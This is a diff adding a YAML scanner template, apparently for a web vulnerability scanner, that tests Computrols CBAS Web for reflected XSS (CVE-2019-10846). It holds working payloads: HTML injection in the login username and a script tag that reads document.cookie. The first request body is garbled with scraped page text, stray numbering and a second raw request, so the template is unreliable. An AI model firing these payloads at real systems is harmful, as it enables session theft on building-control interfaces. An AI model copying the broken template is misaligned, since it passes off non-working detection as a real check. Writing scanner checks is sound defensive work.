@@ -1,0 +1,87 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3068
+CVEId: CVE-2019-10846
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /cbas/index.php?m=auth&a=login
+    Headers: ""
+    PostData: |-
+      username="><marquee>htmlinjection</marquee>&password=&challenge=60753c1b5e449de80e21472b5911594d&response=e16371917371b8b70529737813840c62
+
+      3、
+
+      GET /cbas/index.php?m=auth&a=login&username="><marquee>my milkshake brings all the boys to the yard.</marquee>&password=damn_right HTTP/1.1
+
+      Qingy文库 all right reserved，powered by GitbookFile Modify:
+      2021-07-15 19:49:45
+    AdditionalParams: ""
+    Remark: 第1步：语料记载的登录请求（使用其记载的凭据，会话 Cookie 由引擎自动携带）
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /cbas/index.php?m=auth&a=verifyid
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      username="><script>confirm(document.cookie)</script>&submit_button=Send+Me+a+New+Password+Via+Email
+
+      2、
+    AdditionalParams: ""
+    Remark: 探测请求：注入反射型脚本标记，检查是否原样回显
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: <script
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-79
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - xss
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2019-10846）Computrols CBAS Web反射型xss
+    Description: |-
+      Computrols CBAS Web是美国Computrols公司的一套楼宇自动化系统
+      注入反射型脚本标记，响应原样回显标记即判定（未过滤/未编码）。
+      输出被编码/过滤、上下文为非 HTML 时漏报。
+    Solution: 对输出做 HTML 实体编码；启用 CSP；对输入做过滤。
+    AffectedProducts: （CVE-2019-10846）Computrols CBAS Web反射型xss
+  en:
+    Name: Computrols Reflected XSS
+    Description: |-
+      Injects a reflected script marker; the response echoing it verbatim (unfiltered/unencoded) confirms it.
+      Misses when output is encoded/filtered or the context is not HTML.
+    Solution: HTML-encode output; enable CSP; filter input.
+    AffectedProducts: Computrols
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2019-10846
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
